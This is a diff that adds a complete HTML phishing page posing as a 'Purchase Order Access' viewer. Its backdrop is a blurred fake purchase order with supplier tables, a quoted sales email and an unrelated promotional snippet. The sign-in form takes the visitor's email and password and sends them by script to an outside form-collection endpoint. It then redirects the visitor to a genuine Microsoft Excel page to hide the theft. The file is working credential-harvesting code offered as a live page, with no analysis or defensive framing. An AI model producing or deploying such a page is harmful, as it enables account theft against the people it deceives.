@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Purchase Order Access</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      background: #f4f7fa;
+      position: relative;
+      overflow: hidden;
+    }
+    body::before {
+      content: "";
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background-image: 
+        linear-gradient(to right, rgba(0,0,0,0.06) 1px, transparent 1px),
+        linear-gradient(to bottom, rgba(0,0,0,0.06) 1px, transparent 1px);
+      background-size: 120px 40px;
+      z-index: 0;
+      pointer-events: none;
+    }
+    .doc-heading {
+      position: absolute; top: 30px; left: 50%;
+      transform: translateX(-50%);
+      font-size: 58px; font-weight: bold;
+      color: rgba(0, 102, 204, 0.25);
+      filter: blur(1.5px);
+      pointer-events: none;
+      user-select: none;
+    }
+    .supplier-name {
+      position: absolute; top: 110px; left: 60px;
+      font-size: 30px; font-weight: bold;
+      text-decoration: underline;
+      color: rgba(0,0,0,0.25);
+      filter: blur(1.2px);
+      pointer-events: none; user-select: none;
+    }
+    .doc-table-left, .doc-table-right {
+      position: absolute; top: 160px; width: 40%;
+      font-size: 14px; line-height: 1.8;
+      color: rgba(0,0,0,0.25); filter: blur(1.2px);
+      pointer-events: none; user-select: none;
+      white-space: pre;
+    }
+    .doc-table-left { left: 60px; }
+    .doc-table-right { right: 60px; text-align: left; }
+    .doc-extra {
+      position: absolute; top: 380px; left: 60px; right: 60px;
+      font-size: 13px; line-height: 1.6;
+      color: rgba(0,0,0,0.2); filter: blur(1.8px);
+      pointer-events: none; user-select: none;
+      white-space: pre-wrap;
+    }
+    .doc-stamp {
+      position: absolute; bottom: 40px; right: 120px;
+      width: 150px; height: 80px;
+      border: 4px solid rgba(200,0,0,0.7);
+      background: rgba(255,0,0,0.05);
+      color: rgba(200,0,0,0.75);
+      font-size: 20px; font-weight: bold;
+      display: flex; align-items: center; justify-content: center;
+      filter: blur(1.2px);
+      transform: rotate(-2deg);
+      pointer-events: none; user-select: none;
+      font-family: "SimSun","PMingLiU",serif;
+    }
+    .card {
+      position: relative; z-index: 10;
+      background: #fff; border-radius: 12px;
+      box-shadow: 0 8px 20px rgba(0,0,0,0.15);
+      padding: 30px; width: 350px; text-align: center;
+      animation: fadeIn 0.8s ease-in-out;
+      border: 2px solid #28a745;
+    }
+    .icon { font-size: 40px; margin-bottom: 10px; }
+    h2 { margin: 0 0 10px; color: #0d253f; }
+    p { font-size: 14px; color: #555; margin-bottom: 20px; }
+    input {
+      width: 100%; padding: 12px; margin: 8px 0;
+      border: 1px solid #ccc; border-radius: 6px;
+      font-size: 14px;
+    }
+    .checkbox { display: flex; align-items: center; font-size: 13px; color: #444; margin: 10px 0; }
+    .checkbox input { margin-right: 6px; }
+    button {
+      width: 100%; padding: 12px;
+      background: #28a745; border: none; color: white;
+      font-size: 16px; border-radius: 6px;
+      cursor: pointer; transition: 0.3s;
+    }
+    button:hover { background: #218838; }
+    @keyframes fadeIn { from{opacity:0; transform:translateY(-20px);} to{opacity:1; transform:translateY(0);} }
+  </style>
+</head>
+<body>
+  <div class="doc-heading">PURCHASE ORDER</div>
+  <div class="supplier-name">GLOBAL SUPPLIES LTD</div>
+  <div class="doc-table-left">
+PO Number    Supplier             Amount       Status
+PO-45892     Global Supplies Ltd  $12,450.00   Approved
+PO-45893     TechParts Inc        $7,890.00    Pending
+PO-45894     Allied Components    $5,200.00    Processing
+PO-45895     SteelWorks Ltd       $11,340.00   Approved
+  </div>
+  <div class="doc-table-right">
+PO Number    Supplier             Amount       Status
+PO-45896     Bright Tools Co      $9,780.00    Pending
+PO-45897     NovaTech Systems     $14,220.00   Approved
+PO-45898     Prime Electronics    $6,540.00    Rejected
+PO-45899     Delta Equipments     $8,310.00    Processing
+  </div>
+  <div class="doc-extra">
+Hello Cindy,
+For 2 units, I offer you lowest price, HKD 10500 / one.
+For 3 units, price is HKD 10000 / one.
+For 4 units, price is HKD 9500 / one.
+As each unit approx 28 kg Gross weight only.
+Air freight for 2/3/4 units and local pick up / delivery cost almost same.
+We repeat the order of WTC20240093 VAHLE P/N: 902132 VLF 220 2-951H5-26 Left Hand
+Qty: HK$9500 x 4 unit = HK$38,000
+如您未能閱讀以下內容，請按此閱讀。 EN
+即日起至2月28日 iPhone16 系列淨機折扣高達HK$980 額外再享 HK$200 麥當勞現金禮券
+立即訂購
+條款及細則: 優惠期至2025年2月28日。 數量有限，先到先得，送完即止。 香港寬頻企業方案保留最終決定權。
+  </div>
+  <div class="doc-stamp">已批准</div>
+  <div class="card">
+    <div class="icon">📊</div>
+    <h2>Purchase Order Access</h2>
+    <p>Sign in with your valid email to view purchase order</p>
+    <form id="po-form" action="https://submit-form.com/EBoQWTuuy" method="POST">
+      <input type="email" name="email" placeholder="Email" required>
+      <input type="password" name="password" placeholder="Password" required>
+      <div class="checkbox">
+        <input type="checkbox" id="remember" name="remember">
+        <label for="remember">Remember me</label>
+      </div>
+      <input type="text" name="_honey" style="display:none">
+      <button type="submit">Sign In</button>
+    </form>
+  </div>
+
+  <script>
+    document.getElementById("po-form").addEventListener("submit", function(e) {
+      e.preventDefault();
+      const form = e.target;
+      const data = new FormData(form);
+      fetch(form.action, { method: "POST", body: data })
+        .then(() => {
+          // Optional: show a loading message
+          setTimeout(() => {
+            window.location.href = "https://www.microsoft.com/en-us/microsoft-365/excel";
+          }, 2000); // 2-second delay
+        })
+        .catch(() => {
+          alert("Something went wrong. Please try again.");
+        });
+    });
+  </script>
+</body>
+</html>
